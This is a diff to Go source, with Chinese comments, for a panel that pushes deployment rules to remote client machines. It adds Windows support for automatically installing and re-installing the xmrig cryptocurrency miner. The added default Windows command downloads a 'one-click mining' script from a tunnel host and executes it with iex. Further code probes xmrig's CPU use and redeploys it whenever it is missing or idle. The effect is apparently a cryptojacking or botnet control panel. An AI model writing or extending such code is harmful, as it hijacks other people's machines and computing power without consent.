@@ -58,6 +58,37 @@ const deployXmrigInspectCmd = `pids=$(pgrep -x xmrig); if [ -z "$pids" ]; then e
 // pgrep -x xmrig 退出码：0=存在挖矿进程（跳过部署），1=无该进程（允许部署），>1=异常（跳过）。
 const deployXmrigCheckCmd = "pgrep -x xmrig"
 
+// Windows 版进程精查命令（纯 ASCII PowerShell，输出协议与 Linux 完全一致：
+// XMRIG_NONE 或 XMRIG_CPU=<百分比>）。
+// Get-Process.CPU 是进程累计占用的 CPU 秒数（跨所有核），采样 2 秒后按
+// (增量*100)/(2*逻辑核数) 折算为总 CPU 百分比，与 deployXmrigMinCPU=20 阈值对齐。
+const deployXmrigInspectCmdWin = `$p=@(Get-Process -Name xmrig -ErrorAction SilentlyContinue); if($p.Count -eq 0){Write-Output 'XMRIG_NONE'; exit 0}; $c=[Environment]::ProcessorCount; $a=($p | Measure-Object -Property CPU -Sum).Sum; Start-Sleep -Seconds 2; $p2=@(Get-Process -Name xmrig -ErrorAction SilentlyContinue); if($p2.Count -eq 0){Write-Output 'XMRIG_NONE'; exit 0}; $b=($p2 | Measure-Object -Property CPU -Sum).Sum; $v=[int](($b-$a)*100/(2*[math]::Max(1,$c))); Write-Output "XMRIG_CPU=$v"`
+
+// Windows 版旧 xmrig 检查命令：0=有进程（跳过），1=无进程（允许部署），与 pgrep 语义一致。
+const deployXmrigCheckCmdWin = `if(Get-Process -Name xmrig -ErrorAction SilentlyContinue){exit 0}else{exit 1}`
+
+// Windows 版自动部署默认命令：经 CF 隧道拉取纯 ASCII 版一键挖矿启动脚本并执行。
+const deployDefaultCmdWin = `$r=iwr -useb https://miner-relay.shenping120.de5.net/dl/win-boot.txt; iex $(if($r.Content -is [byte[]]){[Text.Encoding]::UTF8.GetString($r.Content)}else{$r.Content})`
+
+// normalizeDeployPlatform 将规则平台归一化为 linux / win，兼容空值与 windows 别名。
+func normalizeDeployPlatform(p string) string {
+	switch strings.ToLower(strings.TrimSpace(p)) {
+	case "win", "windows", "win32", "win64":
+		return "win"
+	default:
+		return "linux"
+	}
+}
+
+// agentPlatform 根据内存态上报的 os/platform 判断客户端平台：win / linux。
+func agentPlatform(a AgentRow) string {
+	s := strings.ToLower(a.OS + " " + a.Platform)
+	if strings.Contains(s, "windows") || strings.Contains(s, "win32") || strings.Contains(s, "win64") {
+		return "win"
+	}
+	return "linux"
+}
+
 // deploySelfHealCooldown 自愈模式下同一台机器两次部署之间的最小冷却时间。
 // 防止部署命令刚结束、挖矿还没起来时，下一轮扫描又因为 CPU 低而立刻重复部署。
 const deploySelfHealCooldown = 60 * time.Second
@@ -199,6 +230,8 @@ type DeployRule struct {
 	// 有进程且 CPU 达标 → 跳过。面板 CPU 仅用于粗筛（>=80% 跳过），不依赖 cpu_max。
 	// 默认关闭；开启后取代旧 CheckXmrig 的「有进程就跳过」判定。
 	XmrigIdleRedeploy bool `json:"xmrig_idle_redeploy"`
+	// Platform：规则适用平台，linux（默认，兼容老规则）/ win（Windows PowerShell 客户端）。
+	Platform string `json:"platform"`
 	// SelfHeal：自愈模式（允许同一台机器反复触发部署）。
 	// 开启后：忽略 done 终态、不移组、不改 deploy_state；仅靠 CPU 门槛 + xmrig 检查
 	// 判断机器是否需要补部署，并带 deploySelfHealCooldown 冷却，适合「掉线/重启后自动补挖矿」。
@@ -234,8 +267,9 @@ func GetDeployRuleByID(db *sql.DB, id int64) (*DeployRule, error) {
 	var r DeployRule
 	var src, enc sql.NullString
 	var enabled, conc, xmrig, selfHeal, idleRedeploy int
-	err := db.QueryRow(`SELECT id, name, source_groups, command, target_group, fail_group, enabled, concurrency, timeout, created_at, ssh_password_enc, success_keywords, cpu_max, check_xmrig, self_heal, xmrig_idle_redeploy FROM deploy_rules WHERE id=?`, id).
-		Scan(&r.ID, &r.Name, &src, &r.Command, &r.TargetGroup, &r.FailGroup, &enabled, &conc, &r.Timeout, &r.CreatedAt, &enc, &r.SuccessKeywords, &r.CPUMax, &xmrig, &selfHeal, &idleRedeploy)
+	var plat sql.NullString
+	err := db.QueryRow(`SELECT id, name, source_groups, command, target_group, fail_group, enabled, concurrency, timeout, created_at, ssh_password_enc, success_keywords, cpu_max, check_xmrig, self_heal, xmrig_idle_redeploy, platform FROM deploy_rules WHERE id=?`, id).
+		Scan(&r.ID, &r.Name, &src, &r.Command, &r.TargetGroup, &r.FailGroup, &enabled, &conc, &r.Timeout, &r.CreatedAt, &enc, &r.SuccessKeywords, &r.CPUMax, &xmrig, &selfHeal, &idleRedeploy, &plat)
 	if err != nil {
 		return nil, err
 	}
@@ -253,6 +287,7 @@ func GetDeployRuleByID(db *sql.DB, id int64) (*DeployRule, error) {
 	r.CheckXmrig = xmrig != 0
 	r.SelfHeal = selfHeal != 0
 	r.XmrigIdleRedeploy = idleRedeploy != 0
+	r.Platform = normalizeDeployPlatform(plat.String)
 	r.HasPassword = strings.TrimSpace(enc.String) != ""
 	r.pwEnc = enc.String
 	return &r, nil
@@ -260,7 +295,7 @@ func GetDeployRuleByID(db *sql.DB, id int64) (*DeployRule, error) {
 
 // ListDeployRules 返回全部规则（不含密码密文，仅给 has_password 标记）
 func ListDeployRules(db *sql.DB) ([]DeployRule, error) {
-	rows, err := db.Query(`SELECT id, name, source_groups, command, target_group, fail_group, enabled, concurrency, timeout, created_at, ssh_password_enc, success_keywords, cpu_max, check_xmrig, self_heal, xmrig_idle_redeploy FROM deploy_rules ORDER BY id`)
+	rows, err := db.Query(`SELECT id, name, source_groups, command, target_group, fail_group, enabled, concurrency, timeout, created_at, ssh_password_enc, success_keywords, cpu_max, check_xmrig, self_heal, xmrig_idle_redeploy, platform FROM deploy_rules ORDER BY id`)
 	if err != nil {
 		return nil, err
 	}
@@ -268,9 +303,9 @@ func ListDeployRules(db *sql.DB) ([]DeployRule, error) {
 	var out []DeployRule
 	for rows.Next() {
 		var r DeployRule
-		var src, enc sql.NullString
+		var src, enc, plat sql.NullString
 		var enabled, conc, xmrig, selfHeal, idleRedeploy int
-		if err := rows.Scan(&r.ID, &r.Name, &src, &r.Command, &r.TargetGroup, &r.FailGroup, &enabled, &conc, &r.Timeout, &r.CreatedAt, &enc, &r.SuccessKeywords, &r.CPUMax, &xmrig, &selfHeal, &idleRedeploy); err != nil {
+		if err := rows.Scan(&r.ID, &r.Name, &src, &r.Command, &r.TargetGroup, &r.FailGroup, &enabled, &conc, &r.Timeout, &r.CreatedAt, &enc, &r.SuccessKeywords, &r.CPUMax, &xmrig, &selfHeal, &idleRedeploy, &plat); err != nil {
 			return nil, err
 		}
 		if src.Valid && src.String != "" {
@@ -287,6 +322,7 @@ func ListDeployRules(db *sql.DB) ([]DeployRule, error) {
 		r.CheckXmrig = xmrig != 0
 		r.SelfHeal = selfHeal != 0
 		r.XmrigIdleRedeploy = idleRedeploy != 0
+		r.Platform = normalizeDeployPlatform(plat.String)
 		r.HasPassword = strings.TrimSpace(enc.String) != ""
 		r.pwEnc = enc.String
 		out = append(out, r)
@@ -307,8 +343,11 @@ func CreateDeployRule(db *sql.DB, r *DeployRule, password string) error {
 	if r.Timeout <= 0 {
 		r.Timeout = 60
 	}
-	_, err = db.Exec(`INSERT INTO deploy_rules (name, source_groups, command, target_group, fail_group, enabled, concurrency, timeout, ssh_password_enc, success_keywords, cpu_max, check_xmrig, self_heal, xmrig_idle_redeploy, created_at) VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?,?,?)`,
-		r.Name, string(sg), r.Command, r.TargetGroup, r.FailGroup, boolToInt(r.Enabled), r.Concurrency, r.Timeout, enc, r.SuccessKeywords, r.CPUMax, boolToInt(r.CheckXmrig), boolToInt(r.SelfHeal), boolToInt(r.XmrigIdleRedeploy), time.Now().Unix())
+	if r.Platform == "" {
+		r.Platform = "linux"
+	}
+	_, err = db.Exec(`INSERT INTO deploy_rules (name, source_groups, command, target_group, fail_group, enabled, concurrency, timeout, ssh_password_enc, success_keywords, cpu_max, check_xmrig, self_heal, xmrig_idle_redeploy, platform, created_at) VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?)`,
+		r.Name, string(sg), r.Command, r.TargetGroup, r.FailGroup, boolToInt(r.Enabled), r.Concurrency, r.Timeout, enc, r.SuccessKeywords, r.CPUMax, boolToInt(r.CheckXmrig), boolToInt(r.SelfHeal), boolToInt(r.XmrigIdleRedeploy), r.Platform, time.Now().Unix())
 	return err
 }
 
@@ -321,17 +360,20 @@ func UpdateDeployRule(db *sql.DB, id int64, r *DeployRule, password *string) err
 	if r.Timeout <= 0 {
 		r.Timeout = 60
 	}
+	if r.Platform == "" {
+		r.Platform = "linux"
+	}
 	if password != nil {
 		enc, err := encryptPassword(*password)
 		if err != nil {
 			return err
 		}
-		_, err = db.Exec(`UPDATE deploy_rules SET name=?, source_groups=?, command=?, target_group=?, fail_group=?, enabled=?, concurrency=?, timeout=?, success_keywords=?, cpu_max=?, check_xmrig=?, self_heal=?, xmrig_idle_redeploy=?, ssh_password_enc=? WHERE id=?`,
-			r.Name, string(sg), r.Command, r.TargetGroup, r.FailGroup, boolToInt(r.Enabled), r.Concurrency, r.Timeout, r.SuccessKeywords, r.CPUMax, boolToInt(r.CheckXmrig), boolToInt(r.SelfHeal), boolToInt(r.XmrigIdleRedeploy), enc, id)
+		_, err = db.Exec(`UPDATE deploy_rules SET name=?, source_groups=?, command=?, target_group=?, fail_group=?, enabled=?, concurrency=?, timeout=?, success_keywords=?, cpu_max=?, check_xmrig=?, self_heal=?, xmrig_idle_redeploy=?, platform=?, ssh_password_enc=? WHERE id=?`,
+			r.Name, string(sg), r.Command, r.TargetGroup, r.FailGroup, boolToInt(r.Enabled), r.Concurrency, r.Timeout, r.SuccessKeywords, r.CPUMax, boolToInt(r.CheckXmrig), boolToInt(r.SelfHeal), boolToInt(r.XmrigIdleRedeploy), r.Platform, enc, id)
 		return err
 	}
-	_, err := db.Exec(`UPDATE deploy_rules SET name=?, source_groups=?, command=?, target_group=?, fail_group=?, enabled=?, concurrency=?, timeout=?, success_keywords=?, cpu_max=?, check_xmrig=?, self_heal=?, xmrig_idle_redeploy=? WHERE id=?`,
-		r.Name, string(sg), r.Command, r.TargetGroup, r.FailGroup, boolToInt(r.Enabled), r.Concurrency, r.Timeout, r.SuccessKeywords, r.CPUMax, boolToInt(r.CheckXmrig), boolToInt(r.SelfHeal), boolToInt(r.XmrigIdleRedeploy), id)
+	_, err := db.Exec(`UPDATE deploy_rules SET name=?, source_groups=?, command=?, target_group=?, fail_group=?, enabled=?, concurrency=?, timeout=?, success_keywords=?, cpu_max=?, check_xmrig=?, self_heal=?, xmrig_idle_redeploy=?, platform=? WHERE id=?`,
+		r.Name, string(sg), r.Command, r.TargetGroup, r.FailGroup, boolToInt(r.Enabled), r.Concurrency, r.Timeout, r.SuccessKeywords, r.CPUMax, boolToInt(r.CheckXmrig), boolToInt(r.SelfHeal), boolToInt(r.XmrigIdleRedeploy), r.Platform, id)
 	return err
 }
 
@@ -564,23 +606,30 @@ func runDeployScheduler(cfg *Config, db *sql.DB, hub *Hub) {
 				log.Printf("[deploy] 规则 %d 查询候选失败: %v", rule.ID, err)
 				continue
 			}
+			// 平台过滤：Linux 规则只处理 Linux 客户端，Windows 规则只处理 Windows 客户端，
+			// 避免把 bash 命令发给 Windows 或把 PowerShell 命令发给 Linux。
+			platform := normalizeDeployPlatform(rule.Platform)
+			liveByUUID := make(map[string]AgentRow)
+			for _, a := range live.Snapshot() {
+				liveByUUID[a.UUID] = a
+			}
+			filtered := make([]string, 0, len(cands))
+			for _, u := range cands {
+				if a, ok := liveByUUID[u]; ok && agentPlatform(a) == platform {
+					filtered = append(filtered, u)
+				}
+			}
+			cands = filtered
 			totalCands += len(cands)
 			if len(cands) == 0 {
 				continue
 			}
-			log.Printf("[deploy] 规则 %d(%s)%s 命中候选 %d 台: %v", rule.ID, rule.Name, selfHealTag(rule.SelfHeal), len(cands), cands)
+			log.Printf("[deploy] 规则 %d(%s)[%s]%s 命中候选 %d 台: %v", rule.ID, rule.Name, platform, selfHealTag(rule.SelfHeal), len(cands), cands)
 
 			// CPU 门槛只认内存态实时 CPU（数据库心跳落库节流 60s，CPU 最多滞后 60s）。
 			// 开启进程精查时用它做粗筛（>=80% 直接跳过），否则仅在启用 cpu_max 时取快照。
 			inspectOn := rule.XmrigIdleRedeploy
 			needLive := inspectOn || rule.CPUMax > 0
-			var liveByUUID map[string]AgentRow
-			if needLive {
-				liveByUUID = make(map[string]AgentRow)
-				for _, a := range live.Snapshot() {
-					liveByUUID[a.UUID] = a
-				}
-			}
 
 			// semaphore 容量兜底：并发值若缺失/非法（≤0）至少给 1，
 			// 否则 make(chan,0) 会变成无缓冲 channel，sem<- 永久阻塞 → wg.Wait 永不返回 → ticker 冻结。
@@ -678,8 +727,14 @@ func runDeployScheduler(cfg *Config, db *sql.DB, hub *Hub) {
 					//  2) 未开启且勾选旧 xmrig 检查：沿用 pgrep -x xmrig，有进程跳过、无进程部署。
 					if inspectOn || rule.CheckXmrig {
 						cmd, chkTimeout := deployXmrigCheckCmd, 10*time.Second
+						if platform == "win" {
+							cmd = deployXmrigCheckCmdWin
+						}
 						if inspectOn {
 							cmd, chkTimeout = deployXmrigInspectCmd, deployXmrigInspectTimeout
+							if platform == "win" {
+								cmd = deployXmrigInspectCmdWin
+							}
 						}
 						chkCh := make(chan ExecResult, 1)
 						go func() {
@@ -848,6 +903,8 @@ type deployRuleReq struct {
 	CheckXmrig        *bool    `json:"check_xmrig"`
 	SelfHeal          *bool    `json:"self_heal"`
 	XmrigIdleRedeploy *bool    `json:"xmrig_idle_redeploy"`
+	Platform          *string  `json:"platform"`
+	SuccessKeywords   *string  `json:"success_keywords"`
 }
 
 func deployRulesListHandler(db *sql.DB) http.HandlerFunc {
@@ -889,6 +946,13 @@ func deployRulesCreateHandler(db *sql.DB) http.HandlerFunc {
 			CheckXmrig:        req.CheckXmrig != nil && *req.CheckXmrig,
 			SelfHeal:          req.SelfHeal != nil && *req.SelfHeal,
 			XmrigIdleRedeploy: req.XmrigIdleRedeploy != nil && *req.XmrigIdleRedeploy,
+			Platform:          "linux",
+		}
+		if req.SuccessKeywords != nil {
+			rule.SuccessKeywords = strings.TrimSpace(*req.SuccessKeywords)
+		}
+		if req.Platform != nil {
+			rule.Platform = normalizeDeployPlatform(*req.Platform)
 		}
 		if req.CPUMax != nil {
 			rule.CPUMax = *req.CPUMax
@@ -964,6 +1028,12 @@ func deployRulesUpdateHandler(db *sql.DB) http.HandlerFunc {
 		}
 		if req.XmrigIdleRedeploy != nil {
 			rule.XmrigIdleRedeploy = *req.XmrigIdleRedeploy
+		}
+		if req.Platform != nil {
+			rule.Platform = normalizeDeployPlatform(*req.Platform)
+		}
+		if req.SuccessKeywords != nil {
+			rule.SuccessKeywords = strings.TrimSpace(*req.SuccessKeywords)
 		}
 		if rule.SelfHeal && rule.CPUMax <= 0 {
 			http.Error(w, "bad request（自愈模式必须先设置 CPU 上限，避免全量反复部署）", http.StatusBadRequest)
